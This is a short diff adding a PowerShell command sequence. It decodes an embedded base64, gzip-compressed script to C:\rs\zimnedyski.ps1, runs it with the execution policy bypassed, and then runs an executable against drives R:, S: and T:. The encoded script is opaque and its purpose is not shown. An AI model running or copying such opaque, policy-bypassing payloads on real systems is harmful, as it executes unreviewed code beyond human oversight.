@@ -1,0 +1,10 @@
+bez-zrzutu
+limit 900
+ps <<XX
+New-Item -ItemType Directory -Force (Split-Path 'C:\rs\zimnedyski.ps1') | Out-Null
+$m=New-Object IO.MemoryStream(,[Convert]::FromBase64String('H4sICACHN2sCA3ppbW5lZHlza2kucHMxAK1SXW+bQBB8968Y0UsBGahxoijCIaqUSn2o0lax1RcbRVezBOrz4XLnj4T6v3ex08h96FuFQBw7zM7O7Bs8V0tN+ZNZVNHKxLhu6rXOzQ2uaUc3SGBLwlaqBeoC9wnGCSYJmuqxtJCFpeYAyCuzQCkNvhNpSGvlvKQcUtM2QIwLXCG+xPmQwQ3J3KDSsOtG91aykUtPHJsGgnv6PaHT9+196tKukNYdjVO3ocK4o0nqassv+xGEVIpB+15RM9+8ZIaOMo6iFyq/xWtJdSX33g3cMd8T97S26GrCqwpmOBv6bRxcBFdBfBmcD/ekDLXnw+50xZ/jve+3PUBsUudDMstD4Qk9FSrzo02Z75wRHEOK5habgx1FpSgVGydwcur8OH528AtjsuFtrS1pi9tk1phZvorszo4OPrIlFu/MXxX+6cvahp/XSrGCY0XL5jliww4J1ieIfws5BvP/hGxLpvZCXVt4EzI2/CptCUe0as8GOewXxpZZwrEiWiG8q5SqDM1rTgjDwQAc5Skg7uyt07foFuEPj4MBDjnxsmnJ04llOm3okXZZktxJyzF6okb4o+5ihusH7lbaRb1Ff5b3E3j89LE0rn/cm6nzGhwn77aDYLh3ERbcxHeyfhpMuVUmltFHXqWVmcZZ9E2qNY1w2BKE9JNXOpQ672QdTjynqKdhnGF/vHpdo+gTPRk2zNRN59sZWh7pAUdxCRz0wco7ReIhe8H5J3MwzW/Gz4ddnwMAAA==')); $g=New-Object IO.Compression.GZipStream($m,[IO.Compression.CompressionMode]::Decompress); $f=[IO.File]::Create('C:\rs\zimnedyski.ps1'); $g.CopyTo($f); $f.Close(); (Get-Item 'C:\rs\zimnedyski.ps1').Length
+XX
+ps <<XX
+powershell -ExecutionPolicy Bypass -File C:\rs\zimnedyski.ps1 3 C:\rs\chodz-s5.exe
+foreach($l in 'R','S','T'){ C:\rs\chodz-s5.exe "${l}:\" 3 4,8,1,16 internal }
+XX
